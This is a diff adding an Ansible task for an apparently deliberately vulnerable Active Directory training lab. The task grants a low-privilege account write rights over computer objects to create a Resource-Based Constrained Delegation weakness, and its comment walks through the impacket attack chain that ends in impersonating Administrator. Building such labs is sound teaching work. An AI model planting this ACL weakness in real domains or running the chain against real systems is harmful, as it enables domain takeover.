@@ -1,0 +1,78 @@
+---
+# DC-only: Resource-Based Constrained Delegation (RBCD) attack surface.
+#
+# Rather than pre-wiring msDS-AllowedToActOnBehalfOfOtherIdentity (which would
+# leave nothing for the student to do), this grants a low-priv principal a
+# dangerous WRITE right (GenericWrite / GenericAll) over a target COMPUTER
+# object. That writable ACL is the real-world RBCD vulnerability: whoever can
+# write the computer object can set its RBCD attribute and take it over.
+#
+# Intended chain (from Kali, as the low-priv principal that got the write right):
+#   # 1) add a computer account you control (default MachineAccountQuota = 10):
+#   impacket-addcomputer -computer-name 'EVIL$' -computer-pass 'EvilPass123!' \
+#       'spidersweb.local/arasta:Backup#Admin2024'
+#   # 2) point the target's RBCD at your computer (uses your GenericWrite):
+#   impacket-rbcd -delegate-from 'EVIL$' -delegate-to 'SRV02$' -action write \
+#       'spidersweb.local/arasta:Backup#Admin2024'
+#   # 3) S4U as Administrator to the target, then PsExec / secretsdump:
+#   impacket-getST -spn 'cifs/SRV02.spidersweb.local' -impersonate Administrator \
+#       'spidersweb.local/EVIL$:EvilPass123!'
+#   export KRB5CCNAME=Administrator.ccache
+#   impacket-psexec -k -no-pass SRV02.spidersweb.local
+#
+# Setting the ACL needs Domain Admin, so this runs on the DC (like the
+# unconstrained-delegation task) and loops over named member computers. If a
+# target is not domain-joined yet it is skipped with a note - re-run later.
+
+- name: Grant a low-priv principal write access over target computer objects (RBCD)
+  ansible.windows.win_powershell:
+    parameters:
+      Target: "{{ item.target }}"
+      Principal: "{{ item.principal }}"
+      Right: "{{ item.right | default('GenericWrite') }}"
+    script: |
+      param($Target, $Principal, $Right)
+      $ErrorActionPreference = 'Stop'
+      Import-Module ActiveDirectory
+      $Ansible.changed = $false
+
+      $name = $Target.TrimEnd('$')
+      $comp = Get-ADComputer -Filter "Name -eq '$name'" -ErrorAction SilentlyContinue
+      if (-not $comp) {
+          Write-Output "target computer '$name' not found - is it domain-joined yet? skipping."
+          return
+      }
+
+      # Resolve the principal (user, group or computer) to a SID.
+      $p = Get-ADObject -LDAPFilter "(sAMAccountName=$Principal)" -Properties objectSid -ErrorAction SilentlyContinue
+      if (-not $p) { $p = Get-ADObject -LDAPFilter "(sAMAccountName=$Principal`$)" -Properties objectSid -ErrorAction SilentlyContinue }
+      if (-not $p) {
+          Write-Output "principal '$Principal' not found - create it first. skipping."
+          return
+      }
+      $sid = [System.Security.Principal.SecurityIdentifier]$p.objectSid
+
+      $dn  = $comp.DistinguishedName
+      $acl = Get-Acl "AD:$dn"
+      $already = $acl.Access | Where-Object {
+          $_.IdentityReference -eq $sid.Translate([System.Security.Principal.NTAccount]) -and
+          $_.ActiveDirectoryRights -match $Right -and $_.AccessControlType -eq 'Allow'
+      }
+      if ($already) {
+          Write-Output "$Principal already holds $Right over $name"
+          return
+      }
+
+      $ace = New-Object System.DirectoryServices.ActiveDirectoryAccessRule(
+          $sid,
+          [System.DirectoryServices.ActiveDirectoryRights]::$Right,
+          'Allow',
+          [System.DirectoryServices.ActiveDirectorySecurityInheritance]::None)
+      $acl.AddAccessRule($ace)
+      Set-Acl "AD:$dn" $acl
+      $Ansible.changed = $true
+      Write-Output "granted $Principal $Right over $name$ (can now configure RBCD / take it over)"
+  loop: "{{ vuln_ad_rbcd_writable_targets }}"
+  loop_control:
+    label: "{{ item.principal }} -> {{ item.target }} ({{ item.right | default('GenericWrite') }})"
+  when: vuln_ad_rbcd_writable_targets | length > 0
